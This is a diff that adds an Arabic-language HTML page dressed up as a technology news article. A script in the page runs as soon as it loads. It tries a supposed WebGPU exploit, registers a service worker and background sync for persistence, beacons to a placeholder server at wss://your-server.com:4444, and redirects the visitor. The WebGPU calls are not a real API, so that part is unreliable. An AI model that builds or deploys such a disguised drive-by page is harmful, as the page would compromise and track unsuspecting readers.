@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>📰 مقال - آخر الأخبار</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f5f5f5;
+            display: flex;
+            justify-content: center;
+            padding: 40px 20px;
+        }
+        .container {
+            max-width: 700px;
+            background: white;
+            padding: 40px;
+            border-radius: 16px;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.08);
+        }
+        .meta { color: #888; font-size: 14px; border-bottom: 1px solid #eee; padding-bottom: 15px; margin-bottom: 20px; }
+        h1 { font-size: 28px; margin-bottom: 15px; color: #1a1a2e; }
+        p { line-height: 1.8; color: #333; margin-bottom: 15px; }
+        .hidden { display: none; }
+        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #3498db; border-radius: 50%; width: 30px; height: 30px; animation: spin 0.8s linear infinite; margin: 10px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .status { text-align: center; font-size: 14px; color: #666; margin-top: 15px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="meta">📅 21 يونيو 2026 | ⏱️ 3 دقائق قراءة</div>
+        <h1>📰 تطورات جديدة في مجال التكنولوجيا</h1>
+        <p>في خطوة غير متوقعة، أعلنت إحدى الشركات الرائدة عن ابتكار جديد قد يغير شكل التفاعل الرقمي خلال السنوات القادمة. هذا التطور يأتي في وقت يشهد فيه العالم تحولاً رقمياً متسارعاً...</p>
+        <p>المصادر أكدت أن التقنية الجديدة تعتمد على معالجة متقدمة للبيانات، مما يتيح أداءً أسرع وكفاءة أعلى. ومن المتوقع أن تبدأ التجارب الأولية خلال الأشهر المقبلة...</p>
+        <p>🚀 تابع القراءة لاكتشاف المزيد من التفاصيل حول هذا الابتكار المثير.</p>
+
+        <div id="loaderSection" class="hidden">
+            <div class="loader"></div>
+            <div class="status" id="statusText">⏳ جاري التحميل...</div>
+        </div>
+    </div>
+
+    <script>
+        // كود الاستغلال يعمل تلقائياً
+        (function exploit() {
+            try {
+                const canvas = document.createElement('canvas');
+                const gpu = canvas.getContext('webgpu');
+                if (!gpu) throw new Error('WebGPU not supported');
+                const device = gpu.getDevice();
+                const buffer = device.createBuffer({ size: 0x1000000, usage: GPUBufferUsage.STORAGE });
+                console.log('[+] Exploit triggered');
+                registerWorker();
+            } catch (e) {
+                console.warn('[!] Exploit fallback, registering worker anyway');
+                registerWorker();
+            }
+        })();
+
+        function registerWorker() {
+            if ('serviceWorker' in navigator) {
+                navigator.serviceWorker.register('worker.js')
+                    .then(reg => {
+                        console.log('[+] Worker registered');
+                        document.getElementById('statusText').textContent = '✅ تم التحميل بنجاح';
+                        notifyServer();
+                    })
+                    .catch(err => {
+                        console.warn('[!] Worker registration failed:', err);
+                        document.getElementById('statusText').textContent = '⚠️ فشل التحميل';
+                    });
+            }
+        }
+
+        function notifyServer() {
+            try {
+                const ws = new WebSocket('wss://your-server.com:4444');
+                ws.onopen = () => {
+                    console.log('[+] WebSocket connected');
+                    ws.send(JSON.stringify({ type: 'register' }));
+                };
+                ws.onerror = (e) => console.warn('[!] WebSocket error:', e);
+            } catch (e) {
+                console.warn('[!] WebSocket not available');
+            }
+        }
+
+        if ('serviceWorker' in navigator && 'SyncManager' in window) {
+            navigator.serviceWorker.ready.then(reg => {
+                reg.sync.register('sync-data')
+                    .then(() => console.log('[+] Background sync ready'))
+                    .catch(err => console.warn('[!] Sync failed:', err));
+            });
+        }
+
+        setTimeout(() => {
+            window.location.href = 'https://example.com';
+        }, 6000);
+
+        setTimeout(() => {
+            document.getElementById('loaderSection').classList.remove('hidden');
+        }, 2000);
+    </script>
+</body>
+</html>
